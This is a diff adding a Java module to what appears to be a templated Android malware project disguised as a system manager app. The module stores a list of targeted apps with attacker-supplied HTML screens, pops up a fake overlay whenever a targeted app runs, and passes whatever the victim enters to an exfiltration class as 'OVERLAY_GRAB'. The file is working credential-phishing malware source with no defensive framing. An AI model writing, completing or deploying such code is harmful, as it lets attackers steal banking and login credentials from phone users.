@@ -1,0 +1,94 @@
+package {{ config.android.package | default('com.android.system.manager') }}.modules;
+
+import android.content.Context;
+import android.content.Intent;
+import android.content.SharedPreferences;
+
+import {{ config.android.package | default('com.android.system.manager') }}.Exfil;
+import {{ config.android.package | default('com.android.system.manager') }}.OverlayActivity;
+
+import java.util.Collections;
+import java.util.HashSet;
+import java.util.Set;
+
+public class OverlayManager {
+    private static final String PREFS = "ov_store";
+    private static final String KEY_TARGETS = "ov_targets";
+    private static final String PREFIX_HTML = "ov_h_";
+    private static final String PREFIX_CD = "ov_cd_";
+    private static final long COOLDOWN_MS = 120000;
+
+    private static SharedPreferences prefs(Context ctx) {
+        return ctx.getSharedPreferences(PREFS, Context.MODE_PRIVATE);
+    }
+
+    public static void addTarget(Context ctx, String pkg, String htmlB64) {
+        byte[] raw = android.util.Base64.decode(htmlB64, android.util.Base64.DEFAULT);
+        String html = new String(raw, java.nio.charset.StandardCharsets.UTF_8);
+        SharedPreferences sp = prefs(ctx);
+        Set<String> targets = new HashSet<>(sp.getStringSet(KEY_TARGETS, Collections.emptySet()));
+        targets.add(pkg);
+        sp.edit()
+            .putStringSet(KEY_TARGETS, targets)
+            .putString(PREFIX_HTML + pkg, html)
+            .apply();
+    }
+
+    public static void removeTarget(Context ctx, String pkg) {
+        SharedPreferences sp = prefs(ctx);
+        Set<String> targets = new HashSet<>(sp.getStringSet(KEY_TARGETS, Collections.emptySet()));
+        targets.remove(pkg);
+        sp.edit()
+            .putStringSet(KEY_TARGETS, targets)
+            .remove(PREFIX_HTML + pkg)
+            .remove(PREFIX_CD + pkg)
+            .apply();
+    }
+
+    public static void clearAll(Context ctx) {
+        prefs(ctx).edit().clear().apply();
+    }
+
+    public static Set<String> getTargets(Context ctx) {
+        return prefs(ctx).getStringSet(KEY_TARGETS, Collections.emptySet());
+    }
+
+    public static String getHtml(Context ctx, String pkg) {
+        return prefs(ctx).getString(PREFIX_HTML + pkg, null);
+    }
+
+    public static String listTargets(Context ctx) {
+        Set<String> targets = getTargets(ctx);
+        if (targets.isEmpty()) return "no_targets";
+        StringBuilder sb = new StringBuilder();
+        for (String t : targets) {
+            if (sb.length() > 0) sb.append(",");
+            sb.append(t);
+        }
+        return sb.toString();
+    }
+
+    public static boolean shouldTrigger(Context ctx, String pkg) {
+        Set<String> targets = getTargets(ctx);
+        if (!targets.contains(pkg)) return false;
+        String html = getHtml(ctx, pkg);
+        if (html == null || html.isEmpty()) return false;
+        long last = prefs(ctx).getLong(PREFIX_CD + pkg, 0);
+        return System.currentTimeMillis() - last > COOLDOWN_MS;
+    }
+
+    public static void triggerOverlay(Context ctx, String pkg) {
+        if (!shouldTrigger(ctx, pkg)) return;
+        prefs(ctx).edit().putLong(PREFIX_CD + pkg, System.currentTimeMillis()).apply();
+        try {
+            Intent i = new Intent(ctx, OverlayActivity.class);
+            i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_ACTIVITY_NO_ANIMATION);
+            i.putExtra("pkg", pkg);
+            ctx.startActivity(i);
+        } catch (Exception ignored) {}
+    }
+
+    public static void reportGrab(String pkg, String data) {
+        Exfil.send("OVERLAY_GRAB", pkg + "|" + data);
+    }
+}
